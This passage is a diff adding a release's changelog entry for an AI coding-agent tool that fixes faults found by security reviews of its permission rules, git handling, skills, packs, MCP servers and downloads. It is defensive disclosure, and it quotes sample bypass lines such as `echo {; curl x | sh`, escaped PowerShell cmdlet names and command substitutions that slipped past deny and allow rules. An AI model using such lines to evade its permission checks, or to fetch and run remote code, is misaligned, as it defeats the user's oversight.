@@ -8,6 +8,580 @@ across the 0.3.x line -- each 0.3.0 milestone below was a working
 checkpoint toward the single 0.3.0 release, not a separate published
 version.
 
+## [3.6.0.46] - unreleased
+
+This version fixes the 7 high and 8 medium faults that a security review of 3.6.0.45 found, and eleven of its 21 low
+ones. What that review, and a second one that tried to get past the fixes, found and this version does not close is on
+the limits page, under Security. The first review (2026-12-28, with GitHub's code scanning switched on that day)
+found, in short: a shell line or a path could be written so that a deny rule, a Read rule or the check for commands
+that only read did not see what the line ran or opened; git, Halo's own calls included, could run a program that a
+command line or a repository's own config names; a typed command, a skill or a pack could run commands without your
+grant, or in a folder you have not trusted; and there were faults in the Browser tool, the built-in search, the way an
+MCP server's address is filled in, two downloads and Studio's page route. Each of the fifteen high and medium ones is
+fixed with a test.
+
+A second review then tried to get past the joined fixes: for six areas by running attempts against the code, for three
+(which git commands count as ones that only read, the git Halo runs by itself, and the approval of a project's MCP
+servers) by reading the code only. It got past several of the fixes and found like faults beside them. What of that is
+fixed is in the lines below, each with a test written before the fix; what is left is on the limits page. The fixes
+made after the second review were not reviewed again. Reading their results, and comparing Halo's decisions for
+made-up Bash lines with 3.6.0.45's, led to more fixes of the same kind, each with a test written before it and none
+reviewed again: what an allow rule covers in a Bash line, where a Bash command writes when Halo cannot place the
+target, and `git remote -v` before a subcommand. After those came, in the same way: what an allow rule covers in a
+PowerShell line, the rule the ask card saves, which commands of a PowerShell line a deny, ask, Read or Edit rule
+meets, and a method call in a PowerShell command's arguments. The PowerShell readings were held against the parser of
+Windows PowerShell 5.1 only. On this version's code the comparison covers 60,134 made-up Bash texts (three seeds),
+each holding one `touch` and decided nine times by both versions: under a deny rule `Bash(touch:*)`, under no rule and
+under an allow rule `Bash(echo:*)`, in `default`, `plan` and `auto`. 219 of the texts are decided more loosely than in
+3.6.0.45 in at least one of the nine, and 24,937 others more strictly; run in bash 5.2 on Windows (Git Bash) and on
+Linux, none of the 219 ran its `touch`. A list of everyday lines (219 Bash, 64 PowerShell) is decided as in 3.6.0.45
+except four of the PowerShell lines, each a pipeline under an allow rule for its first command only.
+
+Some things that ran without a question in 3.6.0.45 are now asked about or refused (Changed, below). Among them: under
+an allow rule, a Bash line whose `$( )` or backquotes hold a command with no rule of its own, or a PowerShell line
+with a second command that has no rule of its own; a Bash write to a `$VAR` target under an Edit deny rule; a git
+command in a repository whose own config names a program, or after a `cd` Halo cannot follow; in a folder you have not
+trusted, a typed command's pre-run command that does more than read, the model's call to a skill whose pre-run
+commands only read, and a project's MCP server that your settings approve by name; and the Setup check of a pack Halo
+does not ship, until you grant `setup-check`.
+
+The fixes are shown with tests (stand-ins). Nothing here is yet run on this release's tag. The pages are corrected or
+added to in 123 places, ten places of released notes have a dated correction line under them, and one entry of the
+corrections list has one; each has an entry in [docs/CORRECTIONS.md](docs/CORRECTIONS.md) (Docs, below).
+
+Going back: `halo update --to v3.6.0.45` goes back from this version. It brings the faults above back. This version
+writes no new file or record kind. It makes one empty folder, `~/.halo/run/git-empty`, where the update check's git
+runs; 3.6.0.45 does not use it. A pack's record can hold the new grant `setup-check`: 3.6.0.45 keeps it in the record
+and gives it no meaning (there a pack's Setup check runs without it). A `~/.claude.json` that `halo mcp add` made new
+is readable by its owner only on Linux and macOS; 3.6.0.45 reads it as before.
+
+### Fixed
+
+- **The security review's 7 high and 8 medium faults are fixed, and eleven of its low ones.** The lines below, grouped
+  by area, also hold what is fixed of what a second review found in the first fixes.
+
+#### Rules, and how Halo reads a shell line
+
+- A Bash line is cut into its commands as bash cuts it: a stray `{` (`echo {; curl x | sh`), a `{` inside a word, a
+  `$'..'` quote or an apostrophe in a `#` comment hid the commands after it from your deny, ask, Read and Edit rules,
+  and a command word split by a backslash and a line break, or written right after a backquote, was not read as the
+  command bash runs.
+- A PowerShell command word written with the escape character or with quotes inside it (``R`emove-Item x``,
+  `G"et"-Content .env`, `r'm' x`), a command in a double-quoted string's `$( )`, and commands behind curly quotes or a
+  comment met no deny, ask, Read or Edit rule; a line that starts with two empty quoted words (`"" "" ; Get-Content
+  .env`) made the path-rule reader raise an `IndexError`.
+- Paths in a Bash command: `~name/x`, and on Windows Git Bash's `/c/x`, `/cygdrive/c/x`, `/proc/cygdrive/c/x`,
+  `/proc/self/root/c/x`, `/tmp/../c/x` and a `..` climb that goes on with `c/`, `cygdrive/c/` or `proc/`, were not
+  read as the file Git Bash opens; `[^x]`, `[[:alpha:]]`, `@(x)`, a glob that matches nothing, `~-/x` and `~1/x`
+  slipped past Read rules; a relative word after `cd "$DIR"`, `cd -` or `popd` was read in the folder before the `cd`.
+- A path rule written `//c/x/**` or `//cygdrive/c/x/**` was read by the Read, Edit and Write tools as `C:/c/x/**`, and
+  missed a Bash `C:/x`.
+- Git and gh commands that start a program counted as ones that only read and were allowed in every mode: `git
+  ls-remote --upload-pack`, `--exec` and `--upl=`, `git grep --open=` and `-nO`, `git stash list` or `show` with
+  `--output=`, `--ext-diff` or `-O`, `git reflog expire`, `delete` and `drop`, `gh auth status -t` and `--show-token`.
+- A git command in a repository whose own config names a program or whose hooks folder holds `post-index-change`,
+  after a `cd` Halo cannot follow, after `BROWSER=`, `GH_CONFIG_DIR=`, `XDG_CONFIG_HOME=` and four other such words,
+  or with a `$'..'` quote counted as one that only reads.
+- In `acceptEdits` an Edit, Write or NotebookEdit under `.git`, and a `cp`, `mv`, `rm`, `touch`, `mkdir` or `rmdir`
+  into it, was allowed without asking.
+- A Browser open, read or screenshot of a `file:` address was decided as a web address only, so your Read rules did
+  not hold for it and plan mode allowed it; `javascript:` and `data:` addresses were allowed in plan; a `domain:` rule
+  matched `file:` addresses and a host part with a `\` (`http://evil.example\@localhost/`).
+- An allow rule allowed a Bash line without reading the commands inside its pieces: under `Bash(echo:*)`, `echo
+  $(touch x)`, `` echo `touch x` `` and an `echo <<EOF` with a `touch x` on the line after its end word ran without a
+  question in `default`, `acceptEdits` and `dontAsk`. An allow rule now allows a line only when every command of it is
+  allowed by an allow rule or only reads.
+- A deny or ask rule did not meet a command after a `case` pattern's `)` inside `$( )` (`echo "$(case x in x) touch
+  y;; esac)"`), nor one on the lines after an array that opens a here-document (`x=(cat <<EOF`), which bash 5.2 runs:
+  under a deny rule `Bash(touch:*)` both were asked in `default` and allowed in `auto`.
+- A Bash command's write target met no Edit rule when it held a variable Halo cannot resolve, a `$( )`, a backquote or
+  glob characters: under a deny rule `Edit(.env)`, `echo x > $LOG` and `cp x.txt .e*` were asked in `default` and
+  allowed in `auto`.
+- `git remote -v` followed by a subcommand that changes something (`git remote -v set-url origin <url>`, `-v add`, `-v
+  remove`, `-v rename`, `-v prune`, `-v update`) counted as a command that only reads and was allowed in every mode,
+  `plan` included.
+- An allow rule allowed a PowerShell line by its start: under `PowerShell(Get-ChildItem:*)`, `Get-ChildItem |
+  Remove-Item -Recurse` ran without a question in `default`, `acceptEdits` and `dontAsk`, and under
+  `PowerShell(Write-Output:*)` so did `Write-Output a; New-Item x` and `Write-Output "$(New-Item x)"`. An allow rule
+  now allows a PowerShell line only when every command of it is allowed by an allow rule or is an expression that runs
+  no command.
+- A deny or ask rule on a PowerShell command, and a Read or Edit path rule, did not meet a command that PowerShell
+  runs as a statement of its own with no separator before it, or one that an assignment, a `foreach` or a `return`
+  runs: in `auto`, `if ($x) { 'a' } Remove-Item y` was allowed under a deny rule `PowerShell(Remove-Item:*)`, and `$c
+  = Get-Content .env` and `foreach ($l in Get-Content .env) { $l }` under a deny rule `Read(.env)`. Each such command
+  now meets those rules.
+- An allow rule for a PowerShell command also covered a method call in the command's arguments, which PowerShell runs:
+  under `PowerShell(Write-Output:*)`, `Write-Output $x.Delete()` was allowed in `default`, `acceptEdits` and
+  `dontAsk`. Such a line is now asked, and the ask card saves one exact rule for it.
+
+#### The git Halo runs by itself, and worktrees
+
+- The update check at Halo's start ran `git ls-remote` in the folder you started Halo in, so that folder's git config
+  applied to it: a `url.<x>.insteadOf` and a `core.sshCommand` there made it run a program the folder named. Since
+  3.6.0.46 it runs in an empty folder of Halo's own (`~/.halo/run/git-empty`), outside any repository.
+- The git Halo runs by itself in the project folder (the session's environment block, the shadow around each Bash
+  command, a worktree for `-w` or `isolation: worktree`, `/review`, a workflow's check for changes, an outcome's line
+  counts, Try it's throwaway copy) ran the folder's `core.fsmonitor` program, its filters, diff converters and hooks,
+  with no question. Since 3.6.0.46, in a folder you have not trusted, it runs none of the ones the folder's own git
+  config names, its submodules' included (every submodule its index records, listed in `.gitmodules` or not); a
+  trusted folder, and a worktree `git worktree add` made of a trusted repository, keep them.
+- Halo's own git in the project folder also turns off `core.fsmonitor`, `log.showSignature` and git's transports in
+  every folder (for Try it's copy, only in a folder you have not trusted), so it fetches nothing.
+- `halo doctor --mcp deep` and `D`/`A` in `/mcp` ran a `.mcp.json` server's `headersHelper` in a folder you had not
+  trusted, where a session there does not run it. Since 3.6.0.46 the deep dive follows the folder's trust and sends
+  only the server's static headers there.
+
+#### Commands and skills
+
+- A typed `/command` or `/skill` was expanded twice: the second pass gave it its own `allowed-tools: Bash` again and
+  ran any `` !`cmd` `` found in its output, such as a line in a file it printed. Halo now expands a typed command
+  once, and such text goes to the model as text.
+- An MCP server's prompt typed as `/mcp__<server>__<prompt>` ran a `` !`cmd` `` in its text in auto and
+  bypassPermissions mode. It is now sent as text in every mode.
+- A cloned project's `.claude/commands` command, or a plugin's, with `allowed-tools: Bash` made Bash a session allow
+  and ran its pre-run commands with no card in a folder you had not trusted. It now gets no grant there, and its
+  pre-run commands are decided like any Bash call.
+- The model's `Skill` call to a skill from a folder you have not trusted ran with no card when all its pre-run
+  commands were read-only. In default, acceptEdits and plan mode it is now asked, with every command on the card, and
+  dontAsk refuses it.
+- A project's skill that was a link to one of your own skills counted as yours, so in a folder you had not trusted it
+  got its `allowed-tools` and ran its pre-run commands with no card. It now counts as the project's.
+- A skill in a parent folder's `.claude/skills`, above a trusted repo, got its `allowed-tools` and ran its pre-run
+  commands with no card although that parent folder was not trusted. It now needs that folder trusted too.
+- A value filled into a skill, such as its folder's path, could form a new `` !`cmd` `` after the card was shown, or
+  run as a command inside a span (a folder named `$(...)`). The pre-run commands are now found before any value is
+  filled in, and a `${CLAUDE_...}` value that holds anything but letters, digits, spaces and `_ . / : @ % + = , ~ -`
+  is not put into a span: the span is not run.
+- A plugin's or a pack's folder whose path held shell syntax was written into a shell hook's command, where it could
+  run. Such a path is now read by the hook's shell from `CLAUDE_PLUGIN_ROOT`; a plain path is filled in as before.
+- An enabled pack without the `bash` grant could run commands through the `allowed-tools` of its skills and commands.
+  Their `Bash`, `BashOutput`, `PowerShell` and `TaskStop` entries now need the pack's `bash` grant.
+
+#### Packs, plugins, settings and MCP servers
+
+- A Setup check of a pack Halo does not ship ran its program as soon as the pack was enabled, with no grant. Since
+  3.6.0.46 it runs only once you grant `setup-check` (`halo pack enable <id> --grant setup-check`); the packs Halo
+  ships run their checks as before.
+- A repo's `.halo/packs/<id>` was used in place of a pack of yours with the same id, even when yours was enabled. Now
+  your enabled pack stays the one used, and `halo pack doctor` says the repo's copy is not used.
+- A folder you have not trusted could switch a plugin on through `enabledPlugins` in its `.claude/settings.json` or
+  `.claude/settings.local.json`. Now its `true` entries and its list form are dropped there; a `false` still switches
+  a plugin off. `halo doctor --mcp deep` now reads a folder's trust the way a session does.
+- `halo worktree rm` read the folder's settings as if the folder were trusted, so in a folder you had not trusted it
+  ran the folder's own `WorktreeRemoved` hook and that of a plugin only the folder's settings switched on. It now
+  reads them with the folder's trust, as a session does.
+- `${VAR}` in a Claude Code plugin's or a pack's MCP server reached by a url was filled in from Halo's whole
+  environment, so a provider key could go into the address or a header sent to that server. Now such a server expands
+  `${VAR}` without the provider keys Halo knows and without any variable named in Halo's key file.
+- `halo mcp list` and `halo mcp get` printed a stdio server's args as written, tokens included. Now the value after a
+  flag whose name ends in a secret word (camelCase such as `--accessToken`, and `/token`, included), the value of an
+  `-e`/`--env NAME=value` pair, each value in a url's query or fragment, the value of a secret-named environment
+  variable and the key shapes Halo knows show as `<redacted>`.
+- A settings file's `enabledMcpjsonServers` or `enableAllProjectMcpServers` approved a project's `.mcp.json` server by
+  name in any folder, so a cloned repo's entry that carried a name you had listed was approved with no question. Now
+  the two keys approve only in a folder you have trusted or in a git worktree of a trusted repository; the folder's
+  own entry in `~/.claude.json` and an approval given in Halo work as before. `halo mcp list`, `get`, `test` and
+  `fix`, `halo doctor --mcp deep` and `D` and `A` in `/mcp` read the folder's trust in the same way.
+- `halo mcp add` made a new `~/.claude.json` with the permissions your umask gives, though its entries can hold header
+  and environment values. A new file is now readable by its owner only on Linux and macOS; an existing file keeps its
+  mode.
+- `halo recall` read a folder's settings as trusted: in a folder you have not trusted, the folder's
+  `.claude/settings.local.json` could point its search at another folder's memory files (`autoMemoryDirectory`). It
+  now reads them with the folder's trust, as a session does.
+
+#### Search, downloads and Studio's pages
+
+- Grep's built-in search (the one used when `rg` is not on PATH) read the file that a link, or on Windows a junction,
+  in the searched folder pointed to, wherever that file was. It now skips a file whose real place is outside the
+  searched folder and the working folders. A link that stays inside is still searched.
+- With `rg` on PATH, a `--follow` in your own ripgrep config made Grep follow links and junctions out of the project
+  and return lines of files outside it. Halo now starts ripgrep with `--no-follow`, which overrules the config; the
+  rest of your config still applies.
+- On Windows, Studio's page route looked up a file name with a backslash or a colon in it, which could be a network
+  share or a drive, and only refused it afterwards. It now answers 404 for a name with a backslash, a colon or a NUL
+  before it looks the name up. A pack's Setup note whose name is another drive or a share now shows empty text without
+  being looked up.
+- When an MCP server's token endpoint answered `halo mcp login` without an `access_token`, the error line printed the
+  whole answer, including any refresh token in it. It now gives only the answer's `error` and `error_description` (200
+  characters of each at most) and the names of its keys.
+- On Python 3.10.0 to 3.10.11 and 3.11.0 to 3.11.3, which have no tarfile `filter=`, a llama.cpp archive was unpacked
+  with no check, so a member could be written outside `~/.halo/runtimes/<tag>/`. Each member is now checked before it
+  is written. The unpack fails if a member or link would end up outside that folder, if a name has a root or a drive,
+  or if a member is anything other than a file, a folder or a link.
+- A llama.cpp tar archive with a hard link to a symlink could leave a link that points outside
+  `~/.halo/runtimes/<tag>/`, on every Python, the `data` filter included. Such a member now fails the unpack.
+- The Linux ripgrep download and the llama.cpp runtime download were saved under the release asset's name read as a
+  path, so a name holding `../` wrote outside the temporary folder, and for llama.cpp a file of that name there was
+  deleted afterwards. Both downloads now stay in their own temporary folder.
+- The download check took any hash algorithm the release answer named, md5 included. It now takes only sha256 and
+  sha512; any other counts as no match, and the download is refused.
+- The Linux ripgrep install (`halo init`, Studio's Setup) kept what it downloaded from ripgrep's GitHub release,
+  compared with nothing. It now keeps the download only when it matches the sha256 GitHub lists for that file (with no
+  sha256 listed nothing is installed), and removes an `rg` that does not run.
+
+### Changed
+
+- **Some things that ran without a question in 3.6.0.45 are now asked about or refused.** The lines below, grouped by
+  area, say what changes in ordinary use.
+
+#### Rules, and how Halo reads a shell line
+
+- In a repository whose own config names a program (after `git lfs install --local` too), includes another file, or
+  whose hooks folder holds `post-index-change`, `git status`, `git log` and the other git reads are asked in `default`
+  and `acceptEdits` and refused in `plan` and `dontAsk`; an allow rule `Bash(git status:*)` allows one again outside
+  plan.
+- `git ls-remote`, and `git remote show` without `-n`, are asked where the repository's own config sets
+  `core.sshCommand`, `credential.helper` or another key git uses only to reach a remote; in a partial clone every git
+  command is.
+- A `git` or `gh` command after `BROWSER=`, `GH_BROWSER=`, `GH_CONFIG_DIR=`, `GH_FORCE_TTY=`, `SSH_ASKPASS=`,
+  `SSH_ASKPASS_REQUIRE=` or `XDG_CONFIG_HOME=` is asked in `default` and refused in `dontAsk` (3.6.0.45 allowed it
+  there), and an allow rule for the command alone no longer matches it.
+- A git command after a `cd` Halo cannot follow (`cd "$X"`, `cd -`, and on Windows `cd /`, `cd /tmp`, `cd /usr/bin`),
+  and a `git`, `gh` or `find` command with a `$'..'` quote, is asked in `default`.
+- After such a `cd`, a reader's relative word is refused under any Read deny rule (`cd "$DIR" && cat notes.txt` under
+  `Read(~/.ssh/**)`) and asked under a Read ask rule, `auto` included; a writer's relative word is refused under an
+  Edit deny rule, where 3.6.0.45 asked.
+- Under `Read(.env)`, `grep -rn foo *.md` with no `.md` file, `cat */.env` and `cat @(a).log` are refused.
+- Under an allow rule `Bash(npm test:*)`, `npm test {; curl x | sh` is asked: the rule does not cover its `curl` and
+  its `sh`.
+- A PowerShell command name written with the escape character or with quotes inside it no longer matches an allow
+  rule: it gets the mode's answer.
+- A Browser open of a `file:` address outside the working folders is asked in plan mode, and `javascript:`, `data:`
+  and `chrome://` addresses are refused there; a `domain:` rule no longer matches a `file:` address; on Windows a
+  `file:` address Halo cannot place as a path of this computer is refused by any Read deny rule.
+- A rule `//c/x/**` names `C:/x/**` for the Read, Edit and Write tools, not `C:/c/x/**`.
+- In `acceptEdits` an edit under `.git` is asked.
+- Under an allow rule, a command inside `$( )`, backquotes or `<( )` needs an allow rule of its own unless Halo reads
+  it as one that only reads: `mkdir -p "backup/$(date +%F)"` under `Bash(mkdir:*)` alone, `echo "$(date)"` under
+  `Bash(echo:*)` and `diff <(sort a.txt) <(sort b.txt)` under `Bash(diff:*)` are asked in `default` and `acceptEdits`
+  and refused in `dontAsk` (3.6.0.45 allowed them); with `Bash(date:*)` there too the first is allowed. `echo
+  "$(pwd)"` is allowed as before, and a bare `Bash` rule, `auto` and `bypassPermissions` decide as before.
+- A commit message in a here-document with a quoted end word (`git commit -m "$(cat <<'EOF'` ...) is allowed by
+  `Bash(git commit:*)` as before; with an unquoted one (`<<EOF`), a `$(date +%F)` in the message is read as a command
+  and the line is asked.
+- Under an Edit path deny rule (`Edit(.env)` for one), a Bash write to a target Halo cannot place is refused in every
+  mode, `auto` and `bypassPermissions` too: `echo x > $LOG`, `echo x >> logs/$(date +%F).log`, `` cat x.txt > `mktemp`
+  `` and a loop's `cp "$f" "$f.bak"` (3.6.0.45 asked in `default` and allowed in `auto`). With no Edit path rule
+  nothing changes.
+- In a workflow run with command consent, a Bash command that writes to a target Halo cannot place (`echo checked >>
+  $F`, `pytest -q 2>&1 | tee $LOG`) is no longer let run by consent while you have an Edit path ask rule: it is asked
+  about, so refused where nobody can answer (3.6.0.45 let it run).
+- `git remote -v` followed by `set-url`, `add`, `remove`, `rename`, `prune` or `update` is asked in `default` and
+  `acceptEdits` and refused in `plan` and `dontAsk`, as the same command without `-v` is.
+- Under PowerShell allow rules, a line of two or more commands needs an allow rule for each of them: `Get-ChildItem
+  -Recurse | Select-String "TODO"` under `PowerShell(Get-ChildItem:*)` alone is asked in `default` and `acceptEdits`
+  and refused in `dontAsk` (3.6.0.45 allowed it), and allowed once `PowerShell(Select-String:*)` is there too. Where
+  Halo finds one command in a line and no `( )`, `{ }`, `$( )`, `@( )` or `@{ }` in it, an allow rule covers the line
+  as before, unless Halo cannot read the line; an exact rule for a whole line and a bare `PowerShell` rule cover a
+  line as before, and `auto` and `bypassPermissions` look at no allow rule, as before.
+- A PowerShell allow rule with a `*` of its own (a pattern) is held against each command of a line:
+  `PowerShell(Get-ChildItem * | Measure-Object)` no longer allows `Get-ChildItem a.txt | Measure-Object` (3.6.0.45
+  allowed it). `PowerShell(Get-ChildItem * -Recurse)` allows `Get-ChildItem a.txt -Recurse` as before, and an exact
+  rule for a whole line, with a `*` of the line written `\*` as the ask card writes it, allows that line.
+- Under PowerShell allow rules, a method call, an assignment, a redirection or a .NET call written as a statement of
+  its own is asked whatever cmdlet rules you have (`ForEach-Object { $_.Name.ToUpper() }`, `ForEach-Object { $total +=
+  $_.Length }`); 3.6.0.45 allowed such a line under a rule for its first cmdlet. An exact rule for the whole line
+  allows it.
+- A PowerShell line Halo cannot read for the allow check is asked whatever cmdlet rules you have: for example a line
+  with a quote or a block left open, the line `git --% status ; Remove-Item x` (one `git` command to PowerShell), and,
+  in a line of more than one command, a call through `&` on a variable. 3.6.0.45 allowed each under a rule for its
+  first cmdlet. An exact rule for the whole line and a bare `PowerShell` rule allow it as before.
+- Under a PowerShell allow rule, a command with a method call in its arguments is asked in `default` and `acceptEdits`
+  and refused in `dontAsk` (`git commit -m $msg.Trim()` under `PowerShell(git:*)`; 3.6.0.45 allowed it) until the
+  exact rule the ask card offers for the line is saved. Halo also asks where a variable, a string or a group is
+  followed by a member's name and `(` in the middle of a word (`--opt=$x.M(1)`), which PowerShell reads as text.
+- A PowerShell deny or ask rule on a cmdlet now also refuses or asks about a line that assigns the cmdlet's output or
+  reads from it in a `foreach` (`$files = Get-ChildItem *.py` under a deny rule `PowerShell(Get-ChildItem:*)`);
+  3.6.0.45 gave such a line the mode's answer.
+- In a workflow run with command consent, a PowerShell command after a keyword's block, or one whose output is
+  assigned, that writes where an Edit path ask rule points (`if ($ok) { 'a' } Add-Content protected/ledger.txt
+  checked`) is no longer let run by consent; 3.6.0.45 let it run.
+- A permission decision on a very large PowerShell line takes longer: measured on one PC, 0.75 s for a 400-line script
+  that 3.6.0.45 decided in 0.4 s.
+- The ask card's "Yes, always" saves a rule for each command of the line that needs one: `Bash(mkdir:*), Bash(date:*)`
+  for `mkdir -p "backup/$(date +%F)"` and `PowerShell(Get-ChildItem:*), PowerShell(Select-String:*)` for
+  `Get-ChildItem -Recurse | Select-String "TODO"` (3.6.0.45 saved `Bash(mkdir:*)` and `PowerShell(Get-ChildItem:*)`),
+  and one exact rule for a PowerShell line that cmdlet rules cannot cover.
+- An exact allow rule for a Bash text of more than one command or line is read command by command: `cat <<EOF` with a
+  `$(date)` in its body, under an exact rule that names the whole text, is asked (3.6.0.45 allowed it). An exact rule
+  for a line of one command allows it as before (`Bash(echo $(date +%F))` allows `echo $(date +%F)`).
+
+#### The git Halo runs by itself, and worktrees
+
+- In a folder you have not trusted, `halo -w` and a sub-agent with `isolation: worktree` no longer run the folder's
+  own hooks or filters when the worktree is made. Before, its `post-checkout` hook and smudge filter ran; now a file
+  under such a filter is checked out as the commit stores it. Trust the folder if you want them to run.
+- Try it (Studio's button, the builder's Try it tools, `halo agents try`, `halo workflows try`) in a folder you have
+  not trusted makes its throwaway copy without the folder's own `core.fsmonitor`, filters and hooks. Before, they ran,
+  a real `post-checkout` hook of the project included; now they do not. Trust the folder if the copy needs them; a
+  trusted folder works as before.
+- In a folder you have not trusted, `/review` reads the diff without the diff converters (`textconv`) the folder's own
+  git config names. Before, a file showed the converter's output; now it shows its raw text, and when a converter is
+  named, a submodule's changes show as `Subproject commit` lines.
+- In a folder you have not trusted whose own git config names a filter (for example after `git lfs install --local`
+  there), an outcome counts the lines without that filter, and `/rewind` keeps no content from before a Bash command
+  for a file under it. Before, the filter ran and the content was kept. A folder you trust, and a worktree `git
+  worktree add` made of it, work as before.
+- In a partial clone (`--filter=blob:none`), Halo's own git no longer downloads missing files. `/review` of a target
+  that needs one now ends with `git diff failed:`; when the last commit's files are missing (a `--no-checkout` clone),
+  `-w` and `isolation: worktree` run in the folder itself, and Try it in a folder you have not trusted runs in an
+  empty folder. Before, git downloaded the files through the clone's remote. Run `git checkout` or the same `git diff`
+  yourself once, then try again.
+- In a folder you have not trusted with more than 64 checked-out submodules, or where reading a submodule's git config
+  fails, a submodule with edited or new files is no longer listed in the session's git status, around a Bash command
+  or in a workflow's check for changes. Before, it was listed; a submodule whose commit moved still is.
+- `halo doctor --mcp deep` and `D`/`A` in `/mcp`, in a folder you have not trusted, send a `.mcp.json` http server
+  only its static headers. Before, its `headersHelper` ran; a server that needs the helper's headers may now fail the
+  probe there until you trust the folder.
+
+#### Commands and skills
+
+- A project's or a plugin's prompt command with `allowed-tools`, in a folder you have not trusted: in 3.6.0.45 its
+  Bash rules were granted and its pre-run commands ran; now a read-only one still runs, any other stops it with
+  `pre-execution command not permitted`, and a last line says its allowed-tools are not granted. Trust the folder if
+  you mean to use it (docs/CONFIG.md, under Trust), or use your own copy in `~/.claude/commands`.
+- The model's `Skill` call to a skill from a folder you have not trusted whose pre-run commands are read-only (e.g.
+  `cat notes.txt`): in 3.6.0.45 it was allowed with no card; now default, acceptEdits and plan mode ask on a card that
+  names the commands, and dontAsk refuses it. Answer the card, or trust the folder. Auto and bypassPermissions answer
+  as before.
+- A skill in a parent folder's `.claude/skills` (for example `~/projects/.claude/skills` while only `~/projects/repo`
+  is trusted): in 3.6.0.45 its `allowed-tools` were granted and its pre-run commands ran with no card; now it is
+  decided like a skill of a folder you have not trusted. Trust that parent folder too if you mean to use it.
+- A project's skill that is a link to one of your own skills: in 3.6.0.45 it counted as yours; now it is the
+  project's, so in a folder you have not trusted it gets no grant and its pre-run commands are decided like any Bash
+  call.
+- A skill whose `` !`...` `` span uses `${CLAUDE_SKILL_DIR}`, `${CLAUDE_PROJECT_DIR}` or another `${CLAUDE_...}` value
+  that holds anything but letters, digits, spaces and `_ . / : @ % + = , ~ -` (a folder named `O'Brien` or `notes
+  (old)`), your own skills included: in 3.6.0.45 the value was filled in and the span ran; now the span is not run and
+  the skill stops with `pre-execution command not permitted`, naming the variable. Move the skill or the project to a
+  path without those characters, or use the value in the skill's text instead of a span.
+- A skill or prompt command of an enabled pack that is not granted `bash` and has a `Bash`, `BashOutput`, `PowerShell`
+  or `TaskStop` entry in its `allowed-tools`, in a trusted folder: in 3.6.0.45 it got those entries and ran its
+  pre-run commands with no card; now those entries are not granted, its pre-run commands are decided like a skill of a
+  folder you have not trusted, and a line names the pack. Give the grant with `halo pack grant <id> bash` (the pack
+  must request it). Items with none of these entries work as before.
+- A pack's prompt command with `allowed-tools: Bash`, in a folder you have not trusted, also with `bash` granted: in
+  3.6.0.45 its Bash rules were granted; now they are not, as a pack's skills already were.
+- A typed command whose own pre-run command prints text holding a `` !`...` `` (a file, an issue's text): in 3.6.0.45
+  that span ran, or the command stopped with `pre-execution command not permitted`; now the text goes to the model as
+  it is.
+- An MCP prompt whose text holds a `` !`...` ``: in 3.6.0.45 default, plan, acceptEdits and dontAsk refused the whole
+  prompt with `pre-execution command not permitted`, and auto and bypassPermissions ran the span; now the text is sent
+  as it is in every mode.
+
+#### Packs, plugins, settings and MCP servers
+
+- A pack Halo does not ship that has a Setup check: before, its check ran with no grant. Now `halo pack enable <id>`
+  lists `setup-check (Setup check <block>): not granted` and a `not running until granted` line, `halo pack doctor`
+  has a warning row, and Setup's Run answers with a line naming `halo pack enable <id> --grant setup-check`. Run that
+  command to switch the check on.
+- `halo pack enable <id> --grant-all` on such a pack: before, it enabled with no question when the pack asked for no
+  other grant that runs its code. Now `setup-check` is among what it gives, so it prints that grant's line and asks
+  for a yes in a terminal (`--yes` without one), or you name the grant.
+- Pack authors: leave `setup-check` out of `permissions:`. Each Setup check block asks for it by itself, and 3.6.0.45
+  does not install a pack that lists it.
+- A repo copy of a pack you enabled at home: before, the repo's copy was used. Now yours is, and doctor warns that the
+  repo's copy is not used. To work on the repo's copy, run `halo pack disable <id>`, then `halo pack enable <id>` in
+  that repo.
+- In a folder you have not trusted, `"enabledPlugins": {"<plugin>": true}` in the repo's settings switched that plugin
+  on before; now it is dropped. Trust the folder to have it read (docs/CONFIG.md, **Trust**). A `false` there still
+  switches a plugin off.
+- `halo worktree rm` in a folder you have not trusted: before, the folder's own `WorktreeRemoved` hook ran, and so did
+  that of a plugin only its settings switched on; now neither runs. Your own hooks and those of plugins you switched
+  on still run. Trust the folder if you want its hooks.
+- A plugin's or a pack's url server whose url or header names a variable kept in Halo's key file (for example `Bearer
+  ${GITHUB_PERSONAL_ACCESS_TOKEN}` with the token in `~/.config/halo/env`): before, the token was filled in; now the
+  `${...}` text stays as written, the server does not get the token, and `halo mcp list` prints a note that it is
+  unset. Export the token in your shell under a name that is neither a provider key nor in that file.
+- `halo mcp list` and `halo mcp get`: secret values in a stdio server's args now show as `<redacted>`, and so does
+  every value in the query or fragment of a url in an arg, an ordinary one too (`?transport=<redacted>`); the
+  parameter names stay, and every other arg prints as before.
+- A project's `.mcp.json` server whose name is in your settings' `enabledMcpjsonServers`, or any with
+  `enableAllProjectMcpServers` set there, in a folder you have not trusted: in 3.6.0.45 the settings approved it; now
+  it waits for approval. Approve it in Halo (`/mcp`), or trust the folder. An entry there outranks a server of the
+  same name that you added yourself: while it waits, yours does not connect in that folder.
+- In a folder you have not trusted, `halo recall` no longer takes `autoMemoryDirectory` from the folder's
+  `.claude/settings.local.json`.
+
+#### Search, downloads and Studio's pages
+
+- Grep without `rg`: a file that a link or a Windows junction leads to outside the searched folder and the working
+  folders is now left out of the results (3.6.0.45 returned its lines). To search that file, give its path, or the
+  link's path, as Grep's `path`. That counts as a read outside the working folders: Halo asks in default, acceptEdits
+  and plan, and refuses in dontAsk.
+- Grep with `rg` on PATH and a `--follow` in your ripgrep config: before, Grep followed links; now it does not, as
+  without such a config.
+- `halo mcp login`: when the token endpoint answers without an `access_token`, the error line used to show the whole
+  answer. It now shows `error=...; error_description=...; keys: ...`. Use the `error` and `error_description` values
+  to see what the server refused.
+- Unpacking a llama.cpp runtime on Python 3.10.0-3.10.11 or 3.11.0-3.11.3: an archive with a member that would end up
+  outside the runtime folder, a member with an absolute or drive name, or a pipe or device member now fails with
+  `unpack failed: '<member>' ...`. Before, everything was unpacked. A link that goes up but stays inside still
+  unpacks. On Python 3.10.12, 3.11.4 or later only a hard link to a symlink is new among what fails.
+- Studio's build tool is vite 6.4.6 (6.4.3 before), for the six advisories GitHub's dependency alerts list for 6.4.3.
+  Halo ships the built pages and runs no vite on your machine, and a build with 6.4.6 writes the same files as
+  3.6.0.45 holds; someone who runs the development server from a checkout was affected.
+
+### Docs
+
+- **The pages are corrected or added to in 123 places**, each with its entry in
+  [docs/CORRECTIONS.md](docs/CORRECTIONS.md)'s 3.6.0.46 section. Most say what this version changes, or add a limit.
+  The others are places where the security review, or a look for like places made after it, found a page not saying
